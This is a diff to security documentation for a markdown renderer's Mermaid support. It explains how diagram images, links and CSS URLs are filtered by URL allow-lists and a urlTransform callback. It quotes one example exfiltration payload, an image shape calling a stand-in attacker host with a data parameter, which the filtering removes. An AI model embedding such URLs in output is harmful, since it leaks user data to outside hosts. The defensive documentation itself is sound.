@@ -246,12 +246,15 @@ export default function ChatMessage({ content, isAIGenerated }) {
 
 Fenced `mermaid` code blocks are not rendered by the rehype pipeline: [`@streamdown/mermaid`](/docs/plugins/mermaid) draws them in the browser, and Mermaid can load images from URLs inside a diagram (`<img>` in HTML labels, `A@{ img: "..." }` shapes, CSS in `themeCSS`) while it lays the diagram out, before anything is displayed.
 
-When a `rehype-harden` entry in `rehypePlugins` restricts URLs (anything stricter than the allow-all `defaultRehypePlugins.harden`), diagrams follow it too:
+When a `rehype-harden` entry in `rehypePlugins` restricts URLs (anything stricter than the allow-all `defaultRehypePlugins.harden`), or when a `urlTransform` callback is provided, diagrams follow it too:
 
 - HTML labels are turned off, so tags in labels render as text. A diagram cannot turn them back on with `%%{init}%%` or frontmatter.
-- `A@{ img: "..." }` shapes whose URL fails `allowedImagePrefixes` are removed from the source before Mermaid renders it, and the node is drawn as a plain node.
+- `A@{ img: "..." }` shapes whose URL fails `allowedImagePrefixes` or `urlTransform` are removed from the source before Mermaid renders it, and the node is drawn as a plain node. Allowed URLs rewritten by `urlTransform` (such as a proxy) are applied before render without being transformed twice.
 - Config and `style`/`classDef` statements that could request a URL (`url(...)`, `image-set`, `@import`, escapes) are removed.
-- The rendered SVG is checked again before it is displayed or downloaded: disallowed `img`/`image` elements are removed, and links that fail `allowedLinkPrefixes` become plain text.
+- Diagram sources over 50,000 characters are rejected before sanitization to bound main-thread work.
+- The rendered SVG is checked again before it is displayed or downloaded: disallowed `img`/`image` elements are removed, and links that fail `allowedLinkPrefixes` or `urlTransform` become plain text.
+
+Note: if you pass `urlTransform`, memoize it (e.g. with `useCallback` or a module-level function) so diagrams are not invalidated and re-rendered on every parent update.
 
 With the [prompt injection configuration](#protecting-against-prompt-injection) above, `A@{ img: "https://attacker.example/p?d=..." }` is dropped from the diagram and never requested.
 
